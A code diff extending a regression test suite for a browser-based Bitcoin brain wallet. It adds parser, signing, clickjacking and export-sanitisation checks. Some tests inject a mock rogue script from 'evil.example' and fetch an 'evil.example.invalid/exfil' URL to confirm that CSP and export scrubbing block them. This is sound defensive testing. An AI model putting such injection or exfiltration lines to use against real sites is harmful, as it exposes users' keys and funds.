@@ -386,6 +386,17 @@ class CDPClient:
 class LocalHTTPServer:
     def __init__(self, directory):
         class QuietHandler(http.server.SimpleHTTPRequestHandler):
+            def do_GET(self):
+                if self.path == "/__test_frame_host.html":
+                    body = b'<!DOCTYPE html><html><body><iframe id="victim" src="/index.html"></iframe></body></html>'
+                    self.send_response(200)
+                    self.send_header("Content-Type", "text/html; charset=utf-8")
+                    self.send_header("Content-Length", str(len(body)))
+                    self.end_headers()
+                    self.wfile.write(body)
+                    return
+                return super().do_GET()
+
             def log_message(self, fmt, *args):
                 pass
 
@@ -637,11 +648,74 @@ out.cryptoChecks.inspectOutputsMatch = (
     insp.outputs[1].valueSats === 48500
 );
 
-// 5. 拒绝未知未来见证版本 v2
+// 5. 拒绝未知未来见证版本 v2 & 拒绝非法 v1 长度
 var v2 = Bech32.encodeSegWitAddress("bc", 2, Crypto.util.hexToBytes("751e76e8199196d454941c45d1b3a323f1433bd6"));
 var v2Rejected = false;
 try { TxSigner.addressToScriptPubKey(v2, false); } catch (e) { v2Rejected = (e.code === "ADDRESS_INVALID"); }
 out.cryptoChecks.v2Rejected = v2Rejected;
+var v1BadLenRejected = false;
+try { Bech32.encodeSegWitAddress("bc", 1, new Array(20).fill(1)); } catch (e) { v1BadLenRejected = true; }
+out.cryptoChecks.v1BadLenRejected = v1BadLenRejected;
+
+// 6. 安全加固专项单测：欧洲逗号金额、Base58/熵 DoS、inspectWif 不泄漏私钥、账单脚本错配、非最小 VarInt
+out.cryptoChecks.commaAmountsSafe = (
+    TxSigner.parseAmountToSats("0,01", "btc") === null &&
+    TxSigner.parseAmountToSats("0,001", "btc") === null &&
+    TxSigner.parseAmountToSats("1,5", "btc") === null &&
+    TxSigner.parseAmountToSats("1,000.5", "btc") === null &&
+    TxSigner.parseAmountToSats("0,001", "sat") === null &&
+    TxSigner.parseAmountToSats("100,000", "sat") === 100000 &&
+    TxSigner.parseAmountToSats("0.01", "btc") === 1000000
+);
+
+var tDos0 = Date.now();
+var hugeB58 = "1".repeat(20000);
+var dosWifRej = false, dosAddrRej = false;
+try { TxSigner.parseWif(hugeB58, false); } catch (e) { dosWifRej = (e.code === "WIF_INVALID"); }
+try { TxSigner.addressToScriptPubKey(hugeB58, false); } catch (e) { dosAddrRej = (e.code === "ADDRESS_INVALID"); }
+var entHuge = PassphraseEntropy.analyze("ab".repeat(10000));
+out.cryptoChecks.dosGuardsFast = (dosWifRej && dosAddrRej && entHuge.length === 20000 && (Date.now() - tDos0) < 500);
+
+var pubOnlyWif = TxSigner.inspectWif(w1.privateKeyWif, false);
+out.cryptoChecks.inspectWifNoSecrets = (
+    pubOnlyWif.p2wpkhAddress === w1.segwitAddress &&
+    pubOnlyWif.privBytes === undefined &&
+    pubOnlyWif.privBigInt === undefined &&
+    pubOnlyWif.wif === undefined
+);
+
+var scriptMismatchRej = false;
+try {
+    TxSigner.parseUnsignedBill(JSON.stringify({
+        v: 1, t: "bbw-tx", net: "main", from: w1.segwitAddress,
+        "in": [{ txid: "aa".repeat(32), vout: 0, sats: 100000, type: "p2pkh" }],
+        out: [{ addr: w2.segwitAddress, sats: 99000 }]
+    }), false);
+} catch (e) { scriptMismatchRej = (e.code === "BILL_SCRIPT_MISMATCH"); }
+out.cryptoChecks.billScriptMismatchRejected = scriptMismatchRej;
+
+var nonMinVarIntRej = false;
+try {
+    // version(4) + non-minimal vinCount(fd 01 00) + minimal tx tail
+    TxSigner.inspectRawTx("02000000fd0100" + "00".repeat(36) + "00ffffffff01" + "1027000000000000" + "0000000000", false);
+} catch (e) { nonMinVarIntRej = (e.code === "RAW_TX_INVALID"); }
+out.cryptoChecks.nonMinVarIntRejected = nonMinVarIntRej;
+
+var emptyWitSegwitRej = false;
+try {
+    // SegWit marker+flag 0001 with 1 input whose witness stack count is 00 (invalid BIP141)
+    TxSigner.inspectRawTx("02000000000101" + "11".repeat(32) + "00000000" + "00ffffffff01" + "1027000000000000" + "00" + "00" + "00000000", false);
+} catch (e) { emptyWitSegwitRej = (e.code === "RAW_TX_INVALID"); }
+out.cryptoChecks.emptyWitSegwitRejected = emptyWitSegwitRej;
+
+// 7. 独立检验 RFC 6979 确定性 ECDSA 签名（secp256k1 标准测试向量：d=1, msg=SHA256("sample")）
+var rfcKey = TxSigner.parseWif("KwDiBf89QgGbjEhKnhXJuH7LrciVrZi3qYjgd9M7rFU73sVHnoWn", false);
+var rfcHash = Crypto.SHA256("sample", { asBytes: true });
+var rfcSig = TxSigner.signRfc6979(rfcHash, rfcKey);
+out.cryptoChecks.rfc6979Vector = {
+    r: rfcSig.r.toString(16),
+    s: rfcSig.s.toString(16)
+};
 
 jscPrint(JSON.stringify(out));
 """
@@ -662,9 +736,28 @@ jscPrint(JSON.stringify(out));
     for k, v in res["cryptoChecks"].items():
         if isinstance(v, bool):
             assert v is True, f"Crypto check failed: {k}"
+    # 独立 Python RFC 6979 (SHA-256, secp256k1, Low-S) 对拍 d=1, msg=SHA256("sample")
+    import hmac as _hmac
+    _x = (1).to_bytes(32, "big")
+    _h1 = hashlib.sha256(b"sample").digest()
+    _h1_int = int.from_bytes(_h1, "big")
+    _z2 = (_h1_int % SECP_N).to_bytes(32, "big")
+    _V, _K = b"\x01" * 32, b"\x00" * 32
+    _K = _hmac.new(_K, _V + b"\x00" + _x + _z2, hashlib.sha256).digest()
+    _V = _hmac.new(_K, _V, hashlib.sha256).digest()
+    _K = _hmac.new(_K, _V + b"\x01" + _x + _z2, hashlib.sha256).digest()
+    _V = _hmac.new(_K, _V, hashlib.sha256).digest()
+    _V = _hmac.new(_K, _V, hashlib.sha256).digest()
+    _k = int.from_bytes(_V, "big")
+    _r = scalar_mult(_k)[0] % SECP_N
+    _s = (pow(_k, SECP_N - 2, SECP_N) * (_h1_int + 1 * _r)) % SECP_N
+    if _s > SECP_N // 2:
+        _s = SECP_N - _s
+    assert int(res["cryptoChecks"]["rfc6979Vector"]["r"], 16) == _r, "RFC 6979 r mismatch!"
+    assert int(res["cryptoChecks"]["rfc6979Vector"]["s"], 16) == _s, "RFC 6979 s (Low-S) mismatch!"
     print(f"  [PASS] 脑钱包 4 模式派生 100% 匹配 Python 参考实现；KeyPool 零滞留")
     print(f"  [PASS] 6 语言 × {res['cryptoChecks']['i18nKeyCount']} 个 i18n 键完全同步；熵值模型正常")
-    print(f"  [PASS] 混合 SegWit+Legacy RFC 6979 确定性签名、输出反解、拒绝未来 v2 版本全部通过")
+    print(f"  [PASS] 混合 SegWit+Legacy + RFC 6979 标准向量对拍 + 全部安全边界单测通过")
 
 
 # =============================================================================
@@ -757,6 +850,20 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
                 comp.dispatchEvent(new Event("change"));
                 document.getElementById("brainview").click();
                 assert(!document.getElementById("brainsegwitblock").classList.contains("segwit-unavailable"), "Segwit block restored");
+                assert(getComputedStyle(document.getElementById("brainweakwarn")).display === "none", "Strong key hides weak warning");
+
+                // 弱口令高危提示检查
+                ppEl.value = "correct horse battery staple";
+                ppEl.dispatchEvent(new Event("input"));
+                cfEl.value = ppEl.value;
+                document.getElementById("brainview").click();
+                assert(getComputedStyle(document.getElementById("brainweakwarn")).display === "block", "Weak passphrase must display danger warning");
+                // 恢复强口令并重新生成供后续流程使用
+                ppEl.value = {json.dumps("Regression Mainnet Source Passphrase 2026!@#")};
+                ppEl.dispatchEvent(new Event("input"));
+                cfEl.value = ppEl.value;
+                document.getElementById("brainview").click();
+                assert(getComputedStyle(document.getElementById("brainweakwarn")).display === "none", "Weak warning cleared for strong key");
 
                 // 切换全部 6 种语言，校验阿拉伯语 RTL
                 var langs = ["en", "fr", "ru", "es", "ar", "zh"];
@@ -958,7 +1065,18 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
                 signOuts[0].querySelector(".tx-out-addr").dispatchEvent(new Event("input"));
                 assert(getComputedStyle(document.getElementById("txreusewarn")).display === "none", "Address reuse warning clears");
 
-                // 防呆 4：BTC / sat 单位双向精确切换 + 图文指引弹窗打开/关闭
+                // 防呆 4：BTC / sat 单位双向精确切换 + 零矿工费提醒 + 无 from 账单提醒 + 图文指引弹窗
+                // 验证零矿工费提醒（临时将输出金额等于全部输入 0.008 BTC）
+                var savedOut1Amt = signOuts[0].querySelector(".tx-out-amount").value;
+                var savedOut2Amt = signOuts[1].querySelector(".tx-out-amount").value;
+                signOuts[0].querySelector(".tx-out-amount").value = "0.005";
+                signOuts[1].querySelector(".tx-out-amount").value = "0.003";
+                signOuts[1].querySelector(".tx-out-amount").dispatchEvent(new Event("input"));
+                assert(getComputedStyle(document.getElementById("txsafetywarn")).display === "block", "Zero-fee warning must display");
+                signOuts[0].querySelector(".tx-out-amount").value = savedOut1Amt;
+                signOuts[1].querySelector(".tx-out-amount").value = savedOut2Amt;
+                signOuts[1].querySelector(".tx-out-amount").dispatchEvent(new Event("input"));
+
                 document.getElementById("txunitsat").click();
                 assert(document.getElementById("txsuminput").textContent === "800,000 sat", "Unit switch to sat exact: " + document.getElementById("txsuminput").textContent);
                 document.getElementById("txunitbtc").click();
@@ -976,7 +1094,36 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
                 assert(/^[0-9a-f]{{64}}$/.test(signedTxid), "Valid 64-hex TXID");
                 assert(document.querySelectorAll("#txsignedqr canvas").length === 1, "Signed TX QR canvas rendered");
 
+                // 安全防呆 5：验证广播节点伪造不同 TXID 会被拦截，以及恶意超高费率会被拒绝/钳制
+                var realMockFetch = window.fetch;
+                window.fetch = function (url, opts) {{
+                    if (url === "https://mempool.space/api/tx" && opts && opts.method === "POST") {{
+                        return Promise.resolve({{ ok: true, status: 200, text: () => Promise.resolve("f".repeat(64)) }});
+                    }}
+                    if (url === "https://mempool.space/api/v1/fees/recommended") {{
+                        return Promise.resolve({{ ok: true, status: 200, json: () => Promise.resolve({{ fastestFee: 999999, halfHourFee: 999999, economyFee: 999999 }}) }});
+                    }}
+                    return realMockFetch(url, opts);
+                }};
+                // 测试恶意费率 999999 被过滤（#txprepfeerate 保持原值 12）
+                document.getElementById("txstepbtnprep").click();
+                document.getElementById("txprepnode").value = "mempool";
+                document.getElementById("txprepfetchbtn").click();
+                await tick(60);
+                assert(document.getElementById("txprepfeerate").value === "12", "Absurd fee rate 999999 must be ignored, got " + document.getElementById("txprepfeerate").value);
+
+                // 测试广播节点返回伪造 TXID 被拦截
+                document.getElementById("txstepbtnsign").click();
+                document.getElementById("txfillbroadcast").click();
+                document.getElementById("txbroadcastnode").value = "mempool";
+                document.getElementById("txbroadcastbtn").click();
+                await tick(60);
+                var spoofRes = document.getElementById("txbroadcastresult");
+                assert(spoofRes.classList.contains("error"), "Spoofed TXID from broadcast API must be rejected: " + spoofRes.textContent);
+                window.fetch = realMockFetch;
+
                 // 前往第 ③ 步链上广播
+                document.getElementById("txstepbtnsign").click();
                 document.getElementById("txfillbroadcast").click();
                 assert(!document.getElementById("txpanelbroad").classList.contains("tx-step-hidden"), "Step 3 active");
                 var previewHtml = document.getElementById("txbroadcastpreview").innerHTML;
@@ -1025,10 +1172,18 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
 
                 var MAIN_ADDR = {json.dumps(main_src["segwitAddress"])};
                 var TEST_ADDR = {json.dumps(test_src["segwitAddress"])};
+                var MANUAL_MAIN_WIF = {json.dumps(main_wrong["privateKeyWif"])};
+
+                // 先在主网手动粘贴一个非脑钱包私钥，验证切入水龙头测试网后会被彻底清空，杜绝主网私钥滞留
+                document.getElementById("txstepbtnsign").click();
+                document.getElementById("txwif").value = MANUAL_MAIN_WIF;
+                document.getElementById("txwif").dispatchEvent(new Event("input"));
+                assert(document.getElementById("txwif").value === MANUAL_MAIN_WIF, "Manual mainnet WIF entered");
 
                 // 从主网切换到「水龙头测试网」
                 document.getElementById("netbtnfaucet").click();
                 assert(BrainWallet.isTestnet() === true, "Switched to testnet");
+                assert(document.getElementById("txwif").value === "", "Manually entered Mainnet WIF MUST be wiped on switch to Testnet");
                 assert(document.body.classList.contains("is-testnet"), "body.is-testnet set");
                 assert(getComputedStyle(document.getElementById("testnet")).display === "block", "Faucet banner visible");
                 // 验证脑钱包结果已立即重算为测试网格式（tb1q + c...），杜绝残留主网地址
@@ -1241,17 +1396,34 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
             # -----------------------------------------------------------------
             # Test 3: 离线单文件版 (.html) 在脏测试网状态下导出 -> 审查脱敏 -> Chrome file:// 实测运行
             # -----------------------------------------------------------------
-            print("\n=== [Layer 3] 离线单文件版 (.html) 导出脱敏审计 + Chrome file:// 离线实测 ===")
+            print("\n=== [Layer 3] 离线单文件版 (.html) 导出脱敏/防扩展注入审计 + Chrome file:// 离线实测 ===")
             exported_html = cdp.eval("""
             (async function () {
                 // 恢复原生 fetch 以便读取本地 css/lib/js 资源打包
                 window.fetch = window.__origFetch;
-                // 故意保持当前处于「水龙头测试网 + 已生成私钥 + 已签名交易」的脏状态，验证导出是否彻底清洗
-                return await OfflineExport.buildStandaloneHtml();
+                // 模拟第三方浏览器扩展向页面注入陌生脚本、样式、iframe 与 DOM 挂件，验证离线导出是否将其全部剥离
+                var rogueScript = document.createElement("script");
+                rogueScript.setAttribute("src", "https://evil.example/injected.js");
+                document.body.appendChild(rogueScript);
+                var rogueInline = document.createElement("script");
+                rogueInline.textContent = "window.__ROGUE_EXT__ = 1;";
+                document.head.appendChild(rogueInline);
+                var rogueDiv = document.createElement("div");
+                rogueDiv.id = "rogue-ext-widget";
+                rogueDiv.textContent = "INJECTED_EXTENSION_MARKER";
+                document.body.appendChild(rogueDiv);
+                try {
+                    // 故意保持当前处于「水龙头测试网 + 已生成私钥 + 已签名交易」的脏状态，验证导出是否彻底清洗
+                    return await OfflineExport.buildStandaloneHtml();
+                } finally {
+                    if (rogueScript.parentNode) rogueScript.parentNode.removeChild(rogueScript);
+                    if (rogueInline.parentNode) rogueInline.parentNode.removeChild(rogueInline);
+                    if (rogueDiv.parentNode) rogueDiv.parentNode.removeChild(rogueDiv);
+                }
             })()
             """)
             assert isinstance(exported_html, str) and len(exported_html) > 400000, "Exported HTML too small"
-            # 严格审计导出的单文件 HTML 绝无任何敏感信息或外部资源依赖
+            # 严格审计导出的单文件 HTML 绝无任何敏感信息、扩展注入物或外部资源依赖
             forbidden_global = [
                 test_src["privateKeyWif"],
                 test_src["segwitAddress"],
@@ -1261,6 +1433,9 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
                 "Regression Mainnet Source Passphrase",
                 "0.008 BTC",
                 "0.001 BTC",
+                "https://evil.example/injected.js",
+                "__ROGUE_EXT__",
+                "INJECTED_EXTENSION_MARKER",
                 'src="lib/',
                 'src="js/',
                 'href="css/',
@@ -1320,15 +1495,83 @@ def run_layer2_and_3_browser_e2e(offline_mode=False):
 
                     document.getElementById("txsignbtn").click();
                     assert(document.getElementById("txresultarea").classList.contains("visible"), "Offline file signing succeeded");
-                    return {{ ok: true, txid: document.getElementById("txsignedtxid").textContent.trim() }};
+                    var txidOut = document.getElementById("txsignedtxid").textContent.trim();
+
+                    // 验证 pagehide 触发时彻底清除所有敏感输入与派生展示
+                    window.dispatchEvent(new Event("pagehide"));
+                    assert(document.getElementById("brainpassphrase").value === "", "pagehide must wipe brainpassphrase");
+                    assert(document.getElementById("brainpassphraseconfirm").value === "", "pagehide must wipe confirm");
+                    assert(document.getElementById("brainbtcprivwif").textContent === "", "pagehide must wipe displayed WIF");
+                    assert(document.getElementById("txwif").value === "", "pagehide must wipe txwif");
+                    assert(Bitcoin.KeyPool.length() === 0, "pagehide KeyPool empty");
+
+                    return {{ ok: true, txid: txidOut }};
                 }})()
                 """)
                 assert r_off["ok"] is True
                 assert not cdp.exceptions and not cdp.console_errors, f"file:// errors: {cdp.exceptions} {cdp.console_errors}"
-                print(f"  [PASS] 脏测试网状态下导出离线单文件（{len(exported_html):,} B）零隐私/零测试网残留")
-                print(f"  [PASS] 导出单文件在 Chrome file:// 离线实测：默认主网 + 脑钱包 + 离线签名通过（TXID={r_off['txid'][:16]}...）")
+                print(f"  [PASS] 脏测试网+模拟扩展注入状态下导出离线单文件（{len(exported_html):,} B）零隐私/零扩展/零测试网残留")
+                print(f"  [PASS] 导出单文件在 Chrome file:// 离线实测：CSP 无报错 + 脑钱包 + 离线签名 + pagehide 擦除通过（TXID={r_off['txid'][:16]}...）")
             finally:
                 os.unlink(offline_path)
+
+            # -----------------------------------------------------------------
+            # Test 4: file:// 直接打开 index.html + 防点击劫持 (iframe) + CSP 外链拦截实测
+            # -----------------------------------------------------------------
+            print("\n=== [Layer 4] Chrome 真实浏览器：file:// index.html CSP 兼容性、防点击劫持与非法外链拦截 ===")
+            cdp.navigate("file://" + os.path.join(ROOT, "index.html"))
+            r_file_idx = cdp.eval("""
+            (function () {
+                return {
+                    ok: location.protocol === "file:" && BrainWallet.isTestnet() === false &&
+                        typeof TxSigner === "object" && typeof I18n === "object" &&
+                        document.getElementById("protocolstatus").className === "status-good"
+                };
+            })()
+            """)
+            assert r_file_idx["ok"] is True, "Direct file:// index.html failed to boot under CSP"
+            assert not cdp.exceptions and not cdp.console_errors, f"file:// index.html CSP/Console errors: {cdp.exceptions} {cdp.console_errors}"
+
+            cdp.navigate(base_url + "/index.html")
+            # 1) 测试 CSP connect-src 拦截非法第三方域
+            csp_blocked = cdp.eval("""
+            (async function () {
+                try {
+                    await fetch("https://evil.example.invalid/exfil");
+                    return false;
+                } catch (e) {
+                    return true;
+                }
+            })()
+            """)
+            assert csp_blocked is True, "CSP connect-src must block unauthorized third-party domain"
+            cdp.console_errors.clear()
+
+            # 2) 测试恶意第三方宿主页面用 <iframe> 嵌套 index.html 时，#frameguard 强制拦截并隐藏 #main
+            cdp.call("Page.navigate", {"url": base_url + "/__test_frame_host.html"})
+            deadline = time.time() + 10
+            framed_ok = False
+            while time.time() < deadline:
+                time.sleep(0.15)
+                res_f = cdp.eval("""
+                (function () {
+                    var ifr = document.getElementById("victim");
+                    if (!ifr || !ifr.contentDocument) return null;
+                    var g = ifr.contentDocument.getElementById("frameguard");
+                    var m = ifr.contentDocument.getElementById("main");
+                    if (!g || !m) return null;
+                    return {
+                        guardDisplay: ifr.contentWindow.getComputedStyle(g).display,
+                        mainDisplay: ifr.contentWindow.getComputedStyle(m).display
+                    };
+                })()
+                """, await_promise=False)
+                if res_f and res_f.get("guardDisplay") == "flex" and res_f.get("mainDisplay") == "none":
+                    framed_ok = True
+                    break
+            assert framed_ok is True, "Iframe embedding MUST activate #frameguard (flex) and hide #main (none)"
+            cdp.console_errors.clear()
+            print("  [PASS] file:// 直接打开 index.html 零 CSP 报错；CSP 阻断非法外链与 iframe 点击劫持防护全部通过")
     finally:
         server.stop()
 
